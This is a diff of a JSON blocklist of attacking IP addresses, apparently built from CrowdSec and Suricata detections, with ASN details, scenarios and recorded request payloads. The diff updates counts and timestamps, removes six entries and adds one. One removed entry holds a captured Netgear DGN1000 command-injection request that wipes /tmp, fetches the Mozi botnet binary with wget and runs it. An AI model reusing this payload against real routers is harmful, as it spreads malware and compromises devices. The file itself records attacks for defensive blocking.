@@ -1,151 +1,13 @@
 {
-  "generated_at": "2026-12-11T13:00:00Z",
+  "generated_at": "2026-12-12T01:00:00Z",
   "ttl_days": 7,
   "scope": "crowdsec",
   "counts": {
-    "total": 49,
-    "v4": 49,
+    "total": 44,
+    "v4": 44,
     "v6": 0
   },
   "items": [
-    {
-      "ip": "74.82.47.4",
-      "family": "v4",
-      "first_seen": "2026-12-05T00:00:00Z",
-      "last_seen": "2026-12-05T00:00:00Z",
-      "scenarios": [
-        "crowdsec/http-technology-probing"
-      ],
-      "sources": [
-        "crowdsec"
-      ],
-      "asn": "6939",
-      "asn_name": "HURRICANE - Hurricane Electric LLC",
-      "asn_prefix": "74.82.0.0/18",
-      "payloads": [
-        "GET /remote/logincheck"
-      ]
-    },
-    {
-      "ip": "66.132.159.70",
-      "family": "v4",
-      "first_seen": "2026-12-04T23:00:00Z",
-      "last_seen": "2026-12-04T23:00:00Z",
-      "scenarios": [
-        "crowdsec/http-bad-user-agent"
-      ],
-      "sources": [
-        "crowdsec"
-      ],
-      "asn": "398324",
-      "asn_name": "CENSYS-ARIN-01 - Censys, Inc.",
-      "asn_prefix": "66.132.159.0/24",
-      "tags": [
-        "mwl:scanner=\"censys\""
-      ],
-      "payloads": [
-        "GET /debug/pprof/",
-        "GET /metrics"
-      ]
-    },
-    {
-      "ip": "66.132.159.115",
-      "family": "v4",
-      "first_seen": "2026-12-04T22:00:00Z",
-      "last_seen": "2026-12-04T22:00:00Z",
-      "scenarios": [
-        "crowdsec/http-bad-user-agent",
-        "crowdsec/http-technology-probing"
-      ],
-      "sources": [
-        "crowdsec"
-      ],
-      "asn": "398324",
-      "asn_name": "CENSYS-ARIN-01 - Censys, Inc.",
-      "asn_prefix": "66.132.159.0/24",
-      "tags": [
-        "mwl:scanner=\"censys\""
-      ],
-      "payloads": [
-        "GET /info.php",
-        "GET /debug/pprof/",
-        "GET /metrics"
-      ]
-    },
-    {
-      "ip": "101.53.228.49",
-      "family": "v4",
-      "first_seen": "2026-12-04T17:00:00Z",
-      "last_seen": "2026-12-04T17:00:00Z",
-      "scenarios": [
-        "crowdsec/http-cve-probing",
-        "crowdsec/netgear_rce",
-        "suricata/SERVER-WEBAPP Netgear DGN1000 series routers authentication bypass attempt"
-      ],
-      "sources": [
-        "crowdsec",
-        "suricata"
-      ],
-      "asn": "9541",
-      "asn_name": "CYBERNET-AP - Cyber Internet Services (Pvt) Ltd.",
-      "asn_prefix": "101.53.228.0/24",
-      "payloads": [
-        "GET /setup.cgi?next_file=netgear.cfg&todo=syscmd&cmd=rm+-rf+/tmp/*&wget+http://101.53.228.49:39263/Mozi.m+-O+/tmp/netgear&sh+netgear&curpath=/&currentsetting.htm=1",
-        "GET /setup.cgi?next_file=netgear.cfg&todo=syscmd&cmd=rm+-rf+/tmp/*;wget+http://101.53.228.49:39263/Mozi.m+-O+/tmp/netgear;sh+netgear&curpath=/&currentsetting.htm=1"
-      ]
-    },
-    {
-      "ip": "172.206.227.239",
-      "family": "v4",
-      "first_seen": "2026-12-04T16:00:00Z",
-      "last_seen": "2026-12-04T16:00:00Z",
-      "scenarios": [
-        "crowdsec/http-technology-probing"
-      ],
-      "sources": [
-        "crowdsec"
-      ],
-      "asn": "8075",
-      "asn_name": "MICROSOFT-CORP-MSN-AS-BLOCK - Microsoft Corporation",
-      "asn_prefix": "172.200.0.0/13",
-      "tags": [
-        "mwl:cloud=\"azure\""
-      ],
-      "payloads": [
-        "GET /owa/auth/x.js"
-      ]
-    },
-    {
-      "ip": "62.210.142.166",
-      "family": "v4",
-      "first_seen": "2026-12-04T13:00:00Z",
-      "last_seen": "2026-12-04T13:00:00Z",
-      "scenarios": [
-        "crowdsec/http-admin-interface-probing",
-        "crowdsec/http-probing",
-        "crowdsec/http-technology-probing"
-      ],
-      "sources": [
-        "crowdsec"
-      ],
-      "asn": "12876",
-      "asn_name": "AS12876 Scaleway SAS",
-      "asn_prefix": "62.210.0.0/16",
-      "payloads": [
-        "GET /admin/index.html",
-        "GET /+CSCOE+/logon.html",
-        "GET /remote/login",
-        "GET /",
-        "GET /login",
-        "GET /manage/account/login",
-        "GET /index.html",
-        "GET /cgi-bin/login.cgi",
-        "GET /login.htm",
-        "GET /login.html",
-        "GET /login.jsp",
-        "GET /doc/index.html"
-      ]
-    },
     {
       "ip": "66.132.172.34",
       "family": "v4",
@@ -1187,6 +1049,7 @@
         "crowdsec"
       ],
       "asn": "14618",
+      "asn_name": "AMAZON-AES - Amazon.com, Inc.",
       "asn_prefix": "54.204.0.0/15",
       "tags": [
         "mwl:cloud=\"aws\""
@@ -1254,6 +1117,28 @@
         "HEAD /old/",
         "HEAD /fr/",
         "HEAD /site1/"
+      ]
+    },
+    {
+      "ip": "66.132.159.79",
+      "family": "v4",
+      "first_seen": "2026-12-11T23:00:00Z",
+      "last_seen": "2026-12-11T23:00:00Z",
+      "scenarios": [
+        "crowdsec/http-bad-user-agent"
+      ],
+      "sources": [
+        "crowdsec"
+      ],
+      "asn": "398324",
+      "asn_name": "CENSYS-ARIN-01 - Censys, Inc.",
+      "asn_prefix": "66.132.159.0/24",
+      "tags": [
+        "mwl:scanner=\"censys\""
+      ],
+      "payloads": [
+        "GET /debug/pprof/",
+        "GET /metrics"
       ]
     }
   ]
